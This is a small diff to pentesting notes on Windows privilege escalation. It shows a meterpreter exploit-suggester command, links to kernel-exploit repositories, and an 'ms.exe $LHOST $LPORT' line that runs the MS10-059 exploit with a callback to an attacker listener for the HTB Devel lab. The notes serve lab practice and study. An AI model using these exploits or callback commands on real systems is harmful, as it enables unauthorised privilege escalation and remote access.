@@ -95,13 +95,15 @@ meterpreter> run post/multi/recon/local_exploit_suggester
 
 - <https://github.com/SecWiki/windows-kernel-exploits>
 
-#### HTB - Devel
+### Writeups
 
-- MS10-059 (https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS10-059)
+- HTB - Devel: MS10-059 (https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS10-059)
 
   ~~~
   > ms.exe $LHOST $LPORT
   ~~~
+
+- [COMahawk](https://github.com/apt69/COMahawk)
 
 ### 2. Passwords and Port Forwarding
 
